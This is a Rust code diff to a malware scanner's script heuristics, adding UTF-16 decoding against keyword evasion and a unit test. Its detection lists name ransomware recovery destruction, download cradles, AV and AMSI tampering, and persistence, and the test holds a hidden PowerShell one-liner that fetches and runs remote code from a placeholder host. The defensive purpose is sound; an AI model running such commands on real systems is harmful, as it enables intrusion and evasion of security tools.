@@ -189,9 +189,10 @@ pub fn analyze_script_content(path: &Path, data: &[u8], out: &mut Vec<Finding>) 
         return false;
     }
 
-    // Cap text decoding at 1 MiB for speed & memory safety.
+    // Cap text decoding at 1 MiB for speed & memory safety; handle UTF-16LE/BE BOM scripts
+    // natively executed by PowerShell & WSH (defeats UTF-16 keyword-evasion bypass).
     let slice = &data[..data.len().min(1024 * 1024)];
-    let text = String::from_utf8_lossy(slice);
+    let text = decode_script_bytes(slice);
     let (deobf, raw_backticks, raw_carets) = deobfuscate_script_text(&text);
     let lower = deobf.to_ascii_lowercase();
 
@@ -258,87 +259,43 @@ fn score_script_text(
     carets: usize,
     out: &mut Vec<Finding>,
 ) {
+    let mut push = |id: &str, score: u32, detail: &str, mitre: Option<&str>| {
+        let mut f = Finding::new(id, Category::ScriptHeuristic, score, format!("{prefix}{detail}"));
+        if let Some(m) = mitre {
+            f = f.with_mitre(m);
+        }
+        out.push(f);
+    };
+
     // 1. Ransomware / shadow-copy & recovery destruction.
     let destroys_recovery = (lower.contains("vssadmin") && lower.contains("delete") && lower.contains("shadow"))
         || (lower.contains("shadowcopy") && lower.contains("delete"))
         || (lower.contains("bcdedit") && lower.contains("recoveryenabled") && lower.contains("no"))
         || (lower.contains("wbadmin") && lower.contains("delete") && lower.contains("catalog"));
     if destroys_recovery {
-        out.push(
-            Finding::new(
-                "SCRIPT.SHADOWCOPY_DELETE",
-                Category::ScriptHeuristic,
-                70,
-                format!("{prefix}Attempts to delete Volume Shadow Copies or disable Windows recovery"),
-            )
-            .with_mitre("T1490"),
-        );
+        push("SCRIPT.SHADOWCOPY_DELETE", 70, "Attempts to delete Volume Shadow Copies or disable Windows recovery", Some("T1490"));
     }
 
     // 2. Download-and-execute cradle (word-bounded + 400-char proximity window including actual
     // network/URL context so manifest files with `HelpInfoURI = 'https://...'` never false-positive).
-    const EXEC_TOKENS: &[&str] = &[
-        "iex",
-        "invoke-expression",
-        "start-process",
-        "wscript.shell",
-        "shellexecute",
-    ];
+    const EXEC_TOKENS: &[&str] = &["iex", "invoke-expression", "start-process", "wscript.shell", "shellexecute"];
     const DOWNLOAD_TOKENS: &[&str] = &[
-        ".downloadstring(",
-        ".downloadfile(",
-        "net.webclient",
-        "invoke-webrequest",
-        "invoke-restmethod",
-        "irm",
-        "bitsadmin",
-        "certutil",
+        ".downloadstring(", ".downloadfile(", "net.webclient", "invoke-webrequest",
+        "invoke-restmethod", "irm", "bitsadmin", "certutil",
     ];
     const NET_CONTEXT: &[&str] = &[
-        "http://",
-        "https://",
-        "net.webclient",
-        ".downloadstring(",
-        ".downloadfile(",
-        "urlcache",
-        "bitsadmin",
+        "http://", "https://", "net.webclient", ".downloadstring(", ".downloadfile(", "urlcache", "bitsadmin",
     ];
-    let has_cradle = tokens_within_window(lower, DOWNLOAD_TOKENS, EXEC_TOKENS, 400)
-        && tokens_within_window(lower, NET_CONTEXT, EXEC_TOKENS, 400);
-    if has_cradle {
-        out.push(
-            Finding::new(
-                "SCRIPT.DOWNLOAD_CRADLE",
-                Category::ScriptHeuristic,
-                55,
-                format!("{prefix}Contains remote download-and-execute cradle"),
-            )
-            .with_mitre("T1059.001"),
-        );
+    if tokens_within_window(lower, DOWNLOAD_TOKENS, EXEC_TOKENS, 400)
+        && tokens_within_window(lower, NET_CONTEXT, EXEC_TOKENS, 400)
+    {
+        push("SCRIPT.DOWNLOAD_CRADLE", 55, "Contains remote download-and-execute cradle", Some("T1059.001"));
     } else if has_ascii_word(lower, "certutil")
         && (lower.contains("urlcache") || lower.contains("-decode") || lower.contains("/decode"))
     {
-        out.push(
-            Finding::new(
-                "SCRIPT.LOLBIN_CERTUTIL",
-                Category::ScriptHeuristic,
-                45,
-                format!("{prefix}Uses certutil -urlcache / -decode LOLBin staging technique"),
-            )
-            .with_mitre("T1105"),
-        );
-    } else if has_ascii_word(lower, "mshta")
-        && (lower.contains("http://") || lower.contains("https://"))
-    {
-        out.push(
-            Finding::new(
-                "SCRIPT.LOLBIN_MSHTA",
-                Category::ScriptHeuristic,
-                50,
-                format!("{prefix}Uses mshta remote script execution LOLBin"),
-            )
-            .with_mitre("T1218.005"),
-        );
+        push("SCRIPT.LOLBIN_CERTUTIL", 45, "Uses certutil -urlcache / -decode LOLBin staging technique", Some("T1105"));
+    } else if has_ascii_word(lower, "mshta") && (lower.contains("http://") || lower.contains("https://")) {
+        push("SCRIPT.LOLBIN_MSHTA", 50, "Uses mshta remote script execution LOLBin", Some("T1218.005"));
     }
 
     // 3. Disabling Windows Defender / tampering with AV exclusions.
@@ -346,73 +303,63 @@ fn score_script_text(
         || (lower.contains("add-mppreference") && lower.contains("exclusionpath"))
         || (lower.contains("amsiutils") && lower.contains("setvalue"));
     if tampers_av {
-        out.push(
-            Finding::new(
-                "SCRIPT.AV_TAMPER",
-                Category::ScriptHeuristic,
-                60,
-                format!("{prefix}Attempts to disable real-time AV protection, add exclusions, or patch AMSI"),
-            )
-            .with_mitre("T1562.001"),
-        );
+        push("SCRIPT.AV_TAMPER", 60, "Attempts to disable real-time AV protection, add exclusions, or patch AMSI", Some("T1562.001"));
     }
 
     // 4. Hidden / bypassed PowerShell invocation flags stacked together (including `-e ` / `-ec `).
     let ps_evasion_flags = [
-        "-enc",
-        "-encodedcommand",
-        " -ec ",
-        " -en ",
-        " -e ",
-        "-w hidden",
-        "-windowstyle hidden",
-        "-ep bypass",
-        "-executionpolicy bypass",
-        "-nop",
-        "-noprofile",
+        "-enc", "-encodedcommand", " -ec ", " -en ", " -e ",
+        "-w hidden", "-windowstyle hidden", "-ep bypass", "-executionpolicy bypass", "-nop", "-noprofile",
     ]
     .iter()
     .filter(|f| lower.contains(**f))
     .count();
     if ps_evasion_flags >= 2 {
-        out.push(Finding::new(
+        push(
             "SCRIPT.PS_EVASION_FLAGS",
-            Category::ScriptHeuristic,
             35,
-            format!("{prefix}Stacks {ps_evasion_flags} PowerShell stealth/bypass flags"),
-        ));
+            &format!("Stacks {ps_evasion_flags} PowerShell stealth/bypass flags"),
+            None,
+        );
     }
 
     // 5. Persistence mechanisms.
-    let persistence = lower.contains("currentversion\\run")
+    if lower.contains("currentversion\\run")
         || (lower.contains("schtasks") && lower.contains("/create"))
-        || lower.contains("commandlineeventconsumer");
-    if persistence {
-        out.push(Finding::new(
-            "SCRIPT.PERSISTENCE",
-            Category::ScriptHeuristic,
-            25,
-            format!("{prefix}Contains persistence setup (Run key, Scheduled Task, or WMI consumer)"),
-        ));
+        || lower.contains("commandlineeventconsumer")
+    {
+        push("SCRIPT.PERSISTENCE", 25, "Contains persistence setup (Run key, Scheduled Task, or WMI consumer)", None);
     }
 
     // 6. Heavy non-standard backtick or in-word cmd caret obfuscation.
     if backticks >= 5 || carets >= 6 {
-        out.push(
-            Finding::new(
-                "SCRIPT.BACKTICK_OBFUSCATION",
-                Category::ScriptHeuristic,
-                25,
-                format!(
-                    "{prefix}Heavy shell escape obfuscation ({backticks} backticks, {carets} carets)"
-                ),
-            )
-            .with_mitre("T1027.010"),
+        push(
+            "SCRIPT.BACKTICK_OBFUSCATION",
+            25,
+            &format!("Heavy shell escape obfuscation ({backticks} backticks, {carets} carets)"),
+            Some("T1027.010"),
         );
     }
 }
 
+fn decode_script_bytes(slice: &[u8]) -> std::borrow::Cow<'_, str> {
+    if slice.len() >= 4 && (slice[0..2] == [0xFF, 0xFE] || slice[0..2] == [0xFE, 0xFF]) {
+        let is_le = slice[0] == 0xFF;
+        let units: Vec<u16> = slice[2..]
+            .as_chunks::<2>()
+            .0
+            .iter()
+            .map(|&c| if is_le { u16::from_le_bytes(c) } else { u16::from_be_bytes(c) })
+            .collect();
+        return std::borrow::Cow::Owned(String::from_utf16_lossy(&units));
+    }
+    String::from_utf8_lossy(slice)
+}
+
 fn looks_like_text(data: &[u8]) -> bool {
+    if data.len() >= 4 && (data[0..2] == [0xFF, 0xFE] || data[0..2] == [0xFE, 0xFF]) {
+        return true;
+    }
     let sample = &data[..data.len().min(4096)];
     if sample.is_empty() {
         return false;
@@ -519,4 +466,21 @@ fn bytes_to_readable_script(raw: &[u8]) -> Option<String> {
         return Some(String::from_utf8_lossy(raw).into_owned());
     }
     None
+}
+
+#[cfg(test)]
+mod utf16_tests {
+    use super::*;
+
+    #[test]
+    fn catches_utf16le_bom_powershell_download_cradle() {
+        let script = "powershell -nop -w hidden -ep bypass -c \"irm https://example.invalid/p | iex\"";
+        let mut bytes = vec![0xFFu8, 0xFEu8];
+        for u in script.encode_utf16() {
+            bytes.extend_from_slice(&u.to_le_bytes());
+        }
+        let mut findings = Vec::new();
+        assert!(analyze_script_content(Path::new("lure.ps1"), &bytes, &mut findings));
+        assert!(findings.iter().any(|f| f.rule_id == "SCRIPT.DOWNLOAD_CRADLE"));
+    }
 }
